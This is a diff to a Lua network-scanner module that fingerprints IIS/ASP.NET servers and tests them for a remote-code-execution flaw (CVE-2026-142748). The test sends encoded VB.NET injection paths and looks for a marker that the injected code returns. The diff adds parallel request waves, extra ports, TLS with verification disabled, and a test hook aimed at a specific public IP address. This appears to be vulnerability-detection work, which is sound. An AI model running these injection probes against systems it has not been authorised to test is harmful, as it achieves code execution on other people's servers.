@@ -1,6 +1,89 @@
 local log_debug = logger.core_logger_debug
 local log_info  = logger.core_logger_info
 local log_error = logger.core_logger_error
+local log_sui   = logger.core_logger_sui
+
+
+local function has_iis_and_aspnet(response)
+    -- Isolate the HTTP headers block (before the blank line)
+    local headers = response:match("^(.-)\r?\n\r?\n") or response
+    headers = headers:lower()
+
+    -- Check for IIS marker
+    local has_iis = headers:find("\nserver:%s*microsoft%-iis", 1) ~= nil
+
+    -- Check for ASP.NET markers (headers or session/antiforgery cookies)
+    local has_aspnet = headers:find("\nx%-powered%-by:[^\r\n]*asp%.net", 1) ~= nil
+        or headers:find("\nx%-aspnet%-version:", 1) ~= nil
+        or headers:find("\nx%-aspnetmvc%-version:", 1) ~= nil
+        or headers:find("\nset%-cookie:[^\r\n]*asp%.net_sessionid=", 1) ~= nil
+        or headers:find("\nset%-cookie:[^\r\n]*%.aspnetcore%.", 1) ~= nil
+        or headers:find("\nset%-cookie:[^\r\n]*__requestverificationtoken=", 1) ~= nil
+
+    return has_iis and has_aspnet
+end
+
+local function probe_target(target, use_tls)
+    local sock, err = tcp.connect(target.ip, target.port)
+    if not sock then
+        return nil, err
+    end
+
+    if use_tls then
+        local ok, tls_err = sock:start_tls(target.ip, false)
+        if not ok then
+            sock:close()
+            return nil, tls_err
+        end
+    end
+
+    local request = "GET / HTTP/1.1\r\nHost: " .. target.ip .. "\r\nConnection: close\r\n\r\n"
+    local sent, write_err = sock:write(request)
+    if not sent then
+        sock:close()
+        return nil, write_err
+    end
+
+    local response, read_err, read_code, partial = sock:read()
+    if not response and read_code == "TIMEOUT" then
+        response = partial
+    end
+    sock:close()
+
+    if not response or response == "" then
+        return nil, read_err or "empty response"
+    end
+
+    if not response:match("^HTTP/%d%.%d %d%d%d") then
+        return nil, "no HTTP status line"
+    end
+
+    return has_iis_and_aspnet(response)
+end
+
+-- Returns: found (bool), is_tls (bool), err (string|nil)
+local function detect_iis_aspnet(target, use_tls)
+    local found, err
+
+    if use_tls then
+        found, err = probe_target(target, true)
+        if found ~= nil then
+            return found, true, nil
+        end
+        log_debug("HTTP TLS probe to %s:%d failed: %s; trying plain HTTP", target.ip, target.port, tostring(err))
+    end
+
+    found, err = probe_target(target, false)
+    if found ~= nil then
+        return found, false, nil
+    end
+
+    return false, false, err
+end
+
+
+
+
 
 local LS = "%E2%80%A8"  -- U+2028 line separator: ends the #ExternalSource line
 local LQ = "%E2%80%9C"  -- U+201C / U+201D open and close VB.NET string literals and are
@@ -109,10 +192,6 @@ local WINSXS_DIRS = {
 -- cumulative updates of 2026-12-08. The 4.8 one was also seen on the lab.
 local FIXED_BUILDS = { ["4.8.1"] = { 4, 8, 9366, 0 }, ["4.8"] = { 4, 8, 4813, 0 }, ["4.7"] = { 4, 7, 4152, 0 } }
 
-local function portrule(port)
-    return port == 80 or port == 443
-end
-
 local function path_universal(winsxs_dir, nonce, body)
     body = body or _UNIVERSAL_BODY
     local lines = {}
@@ -138,16 +217,19 @@ local function build_request(host, port, path)
         .. "\r\n"
 end
 
-local function send(ip, port, request, insecure)
+local function send(ip, port, host, tls, request)
     local sock, err = tcp.connect(ip, port)
     if not sock then
         return nil, err or "connect failed"
     end
 
-    if insecure then
-        -- best effort: the host may name these differently
-        if type(sock.setverify) == "function" then pcall(sock.setverify, sock, false) end
-        if type(sock.setverifypeer) == "function" then pcall(sock.setverifypeer, sock, false) end
+    if tls then
+        -- second argument is verify; the trust store is the one loaded at module init
+        local ok, terr = sock:start_tls(host, false)
+        if not ok then
+            sock:close()
+            return nil, terr or "start_tls failed"
+        end
     end
 
     local sent, werr = sock:write(request)
@@ -261,9 +343,9 @@ end
 
 -- The ASP.NET version that a detailed error page shows for a missing page,
 -- or nil when the site does not show it.
-local function runtime_build(ip, port, insecure)
-    local request = build_request(ip, port, "/a%22b.aspx")
-    local response, err = send(ip, port, request, insecure)
+local function runtime_build(ip, port, host, tls)
+    local request = build_request(host, port, "/a%22b.aspx")
+    local response, err = send(ip, port, host, tls, request)
     if not response then
         log_debug("nemesiis: runtime_build send failed (%s)", tostring(err))
         return nil
@@ -271,11 +353,11 @@ local function runtime_build(ip, port, insecure)
     return response:match("ASP%.NET Version:%s*([%d.]+)")
 end
 
--- Returns true when a marker came back, otherwise the HTTP status code.
-local function attempt(ip, port, request, nonce, insecure, verbose)
-    local response, err = send(ip, port, request, insecure)
-    if not response then
-        return nil, err
+-- Returns true when a marker came back, "ERR" on a transport failure, otherwise the HTTP status code.
+local function attempt(ip, port, host, tls, request, nonce, verbose)
+    local response, err = send(ip, port, host, tls, request)
+    if not response or response == "" then
+        return "ERR", err or "empty response"
     end
 
     local sep = response:find("\r\n\r\n", 1, true)
@@ -291,28 +373,33 @@ local function attempt(ip, port, request, nonce, insecure, verbose)
         body = dechunk(body)
     end
     if verbose then
-        log_info("nemesiis: %s", head)
-        log_info("nemesiis: body[%d]: %s", #body, (body:sub(1, 600):gsub("%c", " ")))
+        log_debug("nemesiis: %s", head)
+        log_debug("nemesiis: body[%d]: %s", #body, (body:sub(1, 600):gsub("%c", " ")))
     end
-    log_info("nemesiis: status=%s", status)
+    log_debug("nemesiis: status=%s", status)
 
     local found = body:match("NEMESIIS%-RCE:([^%s<>&\"']+)")
     if found then
         found = found:sub(1, 63)
-        log_info("nemesiis: result=VULNERABLE marker=NEMESIIS-RCE:%s", found)
+        log_debug("nemesiis: result=VULNERABLE marker=NEMESIIS-RCE:%s", found)
+        log_sui("response:\n%s", response)
         return true
     end
 
     if nonce and head:lower():find("\nx%-nemesiis:[ \t]*" .. nonce .. "[ \t]*\r?\n") then
-        log_info("nemesiis: result=VULNERABLE header=X-NemesIIS:%s", nonce)
+        log_debug("nemesiis: result=VULNERABLE header=X-NemesIIS:%s", nonce)
+        log_sui("response:\n%s", response)
         return true
     end
 
-    local code = status:match("^%S+%s+(%d+)")
+    local code = status:match("^%S+%s+(%d%d%d)")
+    if not code then
+        return "ERR", "no HTTP status line: " .. (status:sub(1, 40):gsub("%c", " "))
+    end
     if code == "400" then
         local sender = who_sent_400(body)
         if sender then
-            log_info("nemesiis: 400 from: %s", sender)
+            log_debug("nemesiis: 400 from: %s", sender)
         end
     end
     return code
@@ -323,10 +410,24 @@ local function make_nonce()
     return string.format("%08x", math.random(0, 0x7fffffff))
 end
 
+
+local function portrule(port)
+    return port == 80 or port == 443 or port == 5000 or port == 5001
+        or port == 8000 or port == 8080 or port == 8081 or port == 8181
+        or port == 8443 or port == 8888 or port == 9000 or port == 9443
+end
+
+
 local function action(target)
+    local found, is_tls, err = detect_iis_aspnet(target, target.port ~= 80)
+    if not found then
+        log_debug("nemesiis: %s:%d: not confirmed as IIS with ASP.NET (%s)",
+            target.ip, target.port, err or "no markers")
+        return
+    end
     local ip, port = target.ip, target.port
     local host = target.host or ip
-    local insecure = target.insecure and true or false
+    local tls = is_tls
     local verbose = target.verbose and true or false
 
     local nonce = target.nonce or make_nonce()
@@ -336,57 +437,111 @@ local function action(target)
     end
 
     local names = target.winsxs or WINSXS_DIRS
-    local vulnerable, rejects, forbidden = false, 0, 0
+    local batch = target.batch or 8
 
-    for _, name in ipairs(names) do
-        local path = path_universal(name, nonce)
-        local request = build_request(host, port, path)
-        log_info("nemesiis: %s:%d winsxs=%s", ip, port, name)
-        local started = os.time()
+    -- Each path is its own task, run in waves: enough overlap to hide latency,
+    -- few enough connects that the device and the scheduler keep up.
+    local vulnerable, rejects, forbidden, dead, stop = false, 0, 0, 0, false
+    local last_err
+    local i = 1
 
-        local outcome, err = attempt(ip, port, request, nonce, insecure, verbose)
-        if outcome == nil then
-            log_error("nemesiis: send failed (%s)", tostring(err))
-        elseif outcome == true then
-            vulnerable = true
-            break
-        else
-            log_info("nemesiis: result=not confirmed")
-            if outcome == "500" and os.time() - started >= 1 then
-                -- A compilation takes a fraction of a second; a module that fails first does not.
-                log_info("nemesiis: note: 500 after %d s, long enough for a compilation. The page compiled,"
-                    .. " but the injected VB.NET did not run: the application may compile pages as C#"
-                    .. " (defaultLanguage).", os.time() - started)
+    while i <= #names and not stop do
+        local tasks, outcomes, spawned = {}, {}, 0
+
+        while spawned < batch and i <= #names do
+            local idx, name = i, names[i]
+            i = i + 1
+            spawned = spawned + 1
+            local request = build_request(host, port, path_universal(name, nonce))
+            local task = tcp.spawn(coroutine.create(function()
+                local started = os.time()
+                local outcome, err = attempt(ip, port, host, tls, request, nonce, verbose)
+                -- recorded by index, so the order survives whatever gather returns
+                outcomes[idx] = { name = name, outcome = outcome, err = err, elapsed = os.time() - started }
+            end))
+            if task then
+                tasks[#tasks + 1] = task
+            else
+                outcomes[idx] = { name = name, err = "spawn failed" }
             end
-            rejects = (outcome == "400") and (rejects + 1) or 0
-            forbidden = (outcome == "403") and (forbidden + 1) or 0
-            if rejects >= 2 then
-                -- The patched build rejects the request itself, whatever the directory name.
-                -- Two in a row, because a lone 400 did not repeat on every live host.
-                log_info("nemesiis: stopped: 400 on two names in a row, the remaining names would be"
-                    .. " rejected the same way")
+        end
+
+        if #tasks > 0 then
+            tcp.gather(tasks)
+        end
+
+        local errored = 0
+        for idx = i - spawned, i - 1 do
+            local r = outcomes[idx] or { name = names[idx], err = "no result" }
+            local outcome = r.outcome
+            if outcome == nil then
+                -- spawn failed or the task produced nothing: an internal problem, not the network
+                log_error("nemesiis: %s: %s", tostring(r.name), tostring(r.err))
+            elseif outcome == true then
+                vulnerable = true
+                stop = true
                 break
+            elseif outcome == "ERR" then
+                -- a transport failure says nothing about the path, so it is summarised per wave
+                errored = errored + 1
+                last_err = r.err
+            else
+                log_debug("nemesiis: %s: result=not confirmed", tostring(r.name))
+                if outcome == "500" and (r.elapsed or 0) >= 1 then
+                    -- A compilation takes a fraction of a second; a module that fails first does not.
+                    log_debug("nemesiis: note: 500 after %d s, long enough for a compilation. The page compiled,"
+                        .. " but the injected VB.NET did not run: the application may compile pages as C#"
+                        .. " (defaultLanguage).", r.elapsed)
+                end
+                rejects = (outcome == "400") and (rejects + 1) or 0
+                forbidden = (outcome == "403") and (forbidden + 1) or 0
+                if rejects >= 2 then
+                    -- The patched build rejects the request itself, whatever the directory name.
+                    -- Two in a row, because a lone 400 did not repeat on every live host.
+                    log_debug("nemesiis: stopped: 400 on two names in a row, the remaining names would be"
+                        .. " rejected the same way")
+                    stop = true
+                    break
+                end
+                if forbidden >= 3 then
+                    -- A filter or an access policy refuses the URL shape, whatever the directory name.
+                    log_debug("nemesiis: stopped: 403 on three names in a row, the remaining names would be"
+                        .. " refused the same way")
+                    stop = true
+                    break
+                end
             end
-            if forbidden >= 3 then
-                -- A filter or an access policy refuses the URL shape, whatever the directory name.
-                log_info("nemesiis: stopped: 403 on three names in a row, the remaining names would be"
-                    .. " refused the same way")
-                break
+        end
+
+        if not stop and errored > 0 then
+            log_debug("nemesiis: %d of %d requests failed in transport (%s)",
+                errored, spawned, tostring(last_err))
+            dead = (errored == spawned) and (dead + 1) or 0
+            if dead >= 2 then
+                log_debug("nemesiis: stopped: two waves in a row failed entirely, the transport is not working")
+                stop = true
             end
+        elseif not stop then
+            dead = 0
         end
     end
 
     if not vulnerable then
-        local version = runtime_build(ip, port, insecure)
+        local version = runtime_build(ip, port, host, tls)
         if version then
-            log_info("nemesiis: runtime build: %s", describe_build(version))
+            log_debug("nemesiis: runtime build: %s", describe_build(version))
         end
     end
 
     if vulnerable then
+        log_sui("CONFIRMED!!!, the host at %s:%d is vulnerable to CVE-2026-142748.", ip, port)
         return ("NEMESIIS %s:%d :: VULNERABLE"):format(ip, port)
     end
     return ("NEMESIIS %s:%d :: not confirmed"):format(ip, port)
+end
+
+function Test()
+    action({ip="144.202.69.235", port=80, verbose=true})
 end
 
 return { portrule = portrule, action = action }
